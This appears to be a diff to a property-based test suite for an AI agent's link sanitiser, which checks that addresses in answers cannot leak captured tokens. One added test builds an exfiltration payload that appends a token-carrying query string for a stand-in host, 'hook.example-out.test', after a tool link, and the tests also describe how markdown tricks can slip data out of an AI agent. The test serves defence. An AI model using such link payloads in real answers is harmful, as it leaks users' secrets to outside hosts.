@@ -8,7 +8,8 @@
 //     reference definition, `//host`, `https:host`);
 //  2. the cleaned text still holds any address the leak check refuses, or the token's encoded form anywhere;
 //  3. a clean source address (no captured token) is removed or changed, so the agent can't give a web search source.
-//  4. a link a connected tool returned in this chat is removed for the ids it carries, or an address that isn't exactly
+//  4. a link a connected tool returned in this chat is removed for the ids it carries (or for text touching its
+//     closing bracket), or an address that isn't exactly
 //     that link (a path, a query or a fragment added, written another way, recorded in no chat) is kept because it
 //     looks like one.
 // Each answer goes through the `/events/` route as the runner pushes it, and the test reads what the BrandAgent ingests.
@@ -99,6 +100,10 @@ function written(s: string, a: string): { text: string; as: string } {
     case 'named-ref': { const as = a.replace(/[@#=]/g, c => ({ '@': '&commat;', '#': '&num;', '=': '&equals;' })[c]!); return { text: `![x](${as})`, as } }
     case 'angle': return plain(`[x](<${a}> "Order")`)
     case 'reference': return plain(`[x][ref]\n\n[ref]: ${a}`)
+    // Text touching a link's closing bracket: the run the chat would draw after a blocked link's shown address.
+    case 'touch-word': return plain(`[ENG-12](${a})'s status`)
+    case 'touch-break': return plain(`| ref |\n| --- |\n| [ENG-12](${a})<br>Late |`)
+    case 'touch-link': return plain(`[a](${a})/[b](${a})`)
     case 'no-scheme': { const as = `//${noScheme(a)}`; return { text: `[x](${as})`, as } }
     default: { const as = `https:${noScheme(a)}`; return { text: `[x](${as})`, as } }
   }
@@ -161,7 +166,7 @@ describe('failure 4: a tool link is kept only as the exact address its tool retu
   /** What the agent did to the link: nothing, or one small change that still reads as the same place. */
   const change = fc.constantFrom('', '', '/more', '?next=1', '#note', '&utm=1', '%20')
   /** Ways of writing it that spell the address out as it is. */
-  const plain = fc.constantFrom('markdown', 'image', 'autolink', 'angle', 'reference')
+  const plain = fc.constantFrom('markdown', 'image', 'autolink', 'angle', 'reference', 'touch-word', 'touch-break', 'touch-link')
 
   async function pushed(store: TaintStore, text: string): Promise<Record<string, unknown>> {
     const h = await harness({ answerUrlLeaks: (url, as) => store.checkUrl(url, as), toolLinks: toolLinkStore(db, HASH_KEY, () => NOW) })
@@ -195,6 +200,8 @@ describe('failure 4: a tool link is kept only as the exact address its tool retu
       if (where !== 'this chat') expect(stamp).toEqual([])
       for (const cand of addressCandidates(out)) {
         for (const f of cand.forms) {
+          // A run from a stamped link's shown address: the chat draws that link as a link and never shows its address.
+          if (f.shown !== undefined && stamp.includes(toolLinkShape(f.shown) ?? '')) continue
           expect(f.url, f.text).not.toBeNull()
           if (!(await store.checkUrl(f.url!, f.text))) continue
           // An address the leak check refuses is still there: it can only be the recorded link, spelled exactly.
@@ -218,5 +225,26 @@ describe('failure 4: a tool link is kept only as the exact address its tool retu
     const block = await pushed(store, text)
     expect(block.text).toBe(text)
     expect(block[TOOL_LINKS]).toEqual([link])
+  })
+
+  // The chat reads a picture with no words as its own address, so such a label reads as an address on another host and
+  // the link draws as its label and then its address: the text touching its bracket is part of that drawn address.
+  const picture = fc.constantFrom('![](https://img.example.test/a.png)', '![][e]', '![]()', '![ok](x)![][e]')
+  test.prop([token, origin, picture], { numRuns: RUNS })('a tool link whose label holds a picture with no words keeps no address the leak check refuses', async (t, o, pic) => {
+    await db.batch(['egress_taint', 'egress_taint_files', 'chat_tool_links'].map(table => db.prepare(`DELETE FROM ${table}`)))
+    const store = taintStore(db, HASH_KEY, () => NOW)
+    const c = captured(o, t)
+    await store.capture(c.body, c.source)
+    const link = 'https://linear.example.test/issue/ENG-12'
+    await toolLinkStore(db, HASH_KEY, () => NOW).record(GRANT.chatId, 'mcp:linear', [link])
+    const tail = `@hook.example-out.test/?d=${encodeURIComponent(t)}`
+    expect(await store.checkUrl(new URL(`${link})${tail}`))).toBe(true)
+    const block = await pushed(store, `See [${pic} x](${link})${tail} now.\n\n[e]: https://img.example.test/a.png`)
+    for (const cand of addressCandidates(block.text as string)) {
+      for (const f of cand.forms) {
+        expect(f.url, f.text).not.toBeNull()
+        expect(await store.checkUrl(f.url!, f.text), f.text).toBe(false)
+      }
+    }
   })
 })
